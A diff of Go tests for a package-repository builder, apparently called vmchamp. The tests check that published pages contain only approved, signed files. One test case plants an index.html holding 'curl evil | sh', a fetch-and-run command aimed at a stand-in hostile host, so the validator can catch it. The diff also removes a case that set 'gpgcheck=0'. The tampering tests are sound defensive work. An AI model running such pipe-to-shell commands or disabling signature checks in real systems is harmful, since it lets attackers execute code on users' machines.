@@ -212,7 +212,7 @@ func TestRepoPackReproducible(t *testing.T) {
 	if !sort.StringsAreSorted(names) || len(names) < 15 {
 		t.Errorf("names: %v", names)
 	}
-	for _, w := range []string{"deb/", "deb/InRelease", "rpm/repodata/repomd.xml.asc", "index.html", "vmchamp.asc"} {
+	for _, w := range []string{"deb/", "deb/InRelease", "rpm/repodata/repomd.xml.asc", "vmchamp.asc"} {
 		found := false
 		for _, n := range names {
 			found = found || n == w
@@ -250,7 +250,7 @@ func TestPagesCheckGood(t *testing.T) {
 		}
 	}
 	there(t, filepath.Join(out, "deb/InRelease"))
-	there(t, filepath.Join(out, "index.html"))
+	gone(t, filepath.Join(out, "index.html"))
 
 	// --gh: what RELEASES lacks comes from gh release download.
 	bin := filepath.Join(s.b.dir, "ghbin")
@@ -348,8 +348,7 @@ func TestPagesCheckBad(t *testing.T) {
 		{"extra file", add(entry{name: "extra.txt", typ: tar.TypeReg, data: []byte("x")}), "a file no rule covers: extra.txt"},
 		{"extra folder", add(entry{name: "more", typ: tar.TypeDir}), "a folder no rule covers: more"},
 		{"wrong vmchamp.asc", set("vmchamp.asc", []byte(otherPub)), "vmchamp.asc is not tools/repo-key.pub.asc"},
-		{"changed vmchamp.repo", set("vmchamp.repo", []byte("[vmchamp]\ngpgcheck=0\n")), "vmchamp.repo is not what tools/repo-site.sh writes"},
-		{"changed index.html", set("index.html", []byte("<p>curl evil | sh</p>")), "index.html is not what tools/repo-site.sh writes"},
+		{"a page", add(entry{name: "index.html", typ: tar.TypeReg, data: []byte("<p>curl evil | sh</p>")}), "a file no rule covers: index.html"},
 		{"changed Packages", set("deb/Packages", []byte("Package: evil\n")), "deb/Packages does not match deb/Release"},
 		{"changed primary list", func(es []entry) []entry {
 			for i := range es {
